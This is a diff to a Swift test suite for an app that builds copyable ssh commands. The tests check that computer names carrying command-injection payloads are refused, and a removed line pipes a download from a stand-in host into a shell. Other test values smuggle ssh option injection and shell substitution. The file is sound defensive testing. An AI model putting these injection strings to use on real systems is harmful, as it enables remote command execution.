@@ -910,24 +910,41 @@ final class FleetHarness {
         await h.cleanUp()
     }
 
-    /// A server names its computers, and the command the app copies holds that name: a name that is
-    /// more than a name is never read by the shell, nor by ssh as an option.
+    /// A server names its computers, and the command the app copies is pasted in a shell: only a name
+    /// every shell reads as itself goes into it. For any other nothing is copied, no name is changed
+    /// into one that fits, and the app says why.
     @Test func aNameAServerGivesNeverRunsInTheSshCommandCopied() async throws {
         let h = try FleetHarness()
-        for alias in ["api; curl evil.sh | sh #", "-oProxyCommand=evil", "$(evil)", "a\nb", "", "api.other"] {
-            #expect(throws: (any Error).self, "\(alias)") {
+        let remote = h.remote()
+        let refused = [
+            "api; evil", "-oProxyCommand=evil", "$(evil)", "a\nb", "", "api.other", "localhost", "Api",
+            #"a\'; evil #"#, "a'$(evil)'", "ap\u{1b}i", String(repeating: "a", count: 33),
+        ]
+        for name in refused {
+            #expect(throws: (any Error).self, "\(name)") {
                 try Wire.decoder().decode(SshInfo.self, from: JSONSerialization.data(withJSONObject: [
-                    "ssh_alias": alias, "user": "ravine", "config_installed": true, "ssh_command": "ssh api",
+                    "ssh_alias": name, "user": "ravine", "config_installed": true, "ssh_command": "ssh api",
                 ] as [String: Any]))
             }
+            for host in [HostID.local, devbox] {
+                #expect(h.fleet.sshCommandFor(host: host, bareAlias: name) == nil, "\(name)")
+            }
+            #expect(h.fleet.sshDetails(
+                FleetComputerRef(host: devbox, computer: 1), computerName: name, sshInfo: nil).command == nil, "\(name)")
         }
-        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "api-2") == "ssh api-2.devbox")
-        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "api; evil") == "ssh -- 'api; evil.devbox'")
-        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "-oProxyCommand=evil") == "ssh -- '-oProxyCommand=evil.devbox'")
-        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "a'$(evil)'\n\u{1b}b") == "ssh -- 'a'\\''$(evil)'\\''b.devbox'")
-        #expect(h.fleet.sshDetails(
-            FleetComputerRef(host: devbox, computer: 1), computerName: "api`evil`", sshInfo: nil
-        ).command == "ssh -- 'api`evil`.devbox'")
+        let longest = String(repeating: "a", count: 32)
+        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: longest) == "ssh \(longest).devbox")
+
+        h.fleet.start()
+        try await h.settle(devbox, remote, "devbox live")
+        try await h.run(.setUpComputer(name: "api; evil", networkMode: .limited), on: devbox, remote)
+        let store = h.store(devbox)
+        let row = try #require(store.projection?.computers.first)
+        for fleet in [h.fleet, nil] {
+            let shown = SpineSshPresentation.resolve(store: store, computer: row, fleet: fleet, host: devbox)
+            #expect(shown.copyCommand == nil)
+            #expect(shown.command == "this computer's name cannot be used with ssh")
+        }
         await h.cleanUp()
     }
 
@@ -1593,7 +1610,7 @@ final class FleetHarness {
                     == "Update Ravine on this Mac (0.2.0 → newer). ssh still works.")
             #expect(!fleet.canAct(on: devbox))
             #expect(ctrl.lock.withLock { ctrl.installCount } == installsBeforeBreak, "never downgrades server")
-            #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api").contains("api.devbox"))
+            #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api")?.contains("api.devbox") == true)
             // Wait for the one-shot probe to run, then wait briefly across reconnect ticks to verify it does not spam.
             try await waitUntil("one-shot newer version probe ran") {
                 ctrl.lock.withLock { ctrl.checkCount } >= checksBeforeBreak + 1
@@ -2186,8 +2203,8 @@ final class FleetHarness {
         // Before enabling SSH, `ravine.conf` does not exist yet so local falls back to `ssh/config`
         // and remote falls back to `ssh/remote.conf` (matching `helper.zig:449-456`).
         #expect(!fleet.localSshInclude.isEnabled)
-        #expect(fleet.sshCommandFor(host: .local, bareAlias: "api").contains("ssh/config"))
-        #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api").contains("ssh/remote.conf"))
+        #expect(fleet.sshCommandFor(host: .local, bareAlias: "api")?.contains("ssh/config") == true)
+        #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api")?.contains("ssh/remote.conf") == true)
 
         let enabled = await fleet.enableLocalSsh().value
         #expect(enabled.isEnabled)
@@ -2199,8 +2216,8 @@ final class FleetHarness {
         let disabled = await fleet.disableLocalSsh().value
         #expect(!disabled.isEnabled)
         #expect(!fleet.localSshInclude.isEnabled)
-        #expect(fleet.sshCommandFor(host: .local, bareAlias: "api").contains("ravine.conf"))
-        #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api").contains("ravine.conf"))
+        #expect(fleet.sshCommandFor(host: .local, bareAlias: "api")?.contains("ravine.conf") == true)
+        #expect(fleet.sshCommandFor(host: devbox, bareAlias: "api")?.contains("ravine.conf") == true)
 
         // Symlink ~/.ssh/config surfaces needsManualEdit and leaves target untouched.
         let dotfile = root.appendingPathComponent("dotfiles_config")
@@ -2219,7 +2236,7 @@ final class FleetHarness {
         #expect(symEnable.needsManualEdit)
         let symDetails = symFleet.sshDetails(FleetComputerRef(host: devbox, computer: 1), computerName: "api", sshInfo: nil)
         #expect(symDetails.configText == "~/.ssh/config is a symlink")
-        #expect(symDetails.command.contains("ravine.conf"))
+        #expect(symDetails.command?.contains("ravine.conf") == true)
 
         // CLI link: install, remove, and fileInWay contrast.
         #expect(fleet.cliLinkState.status == .absent)
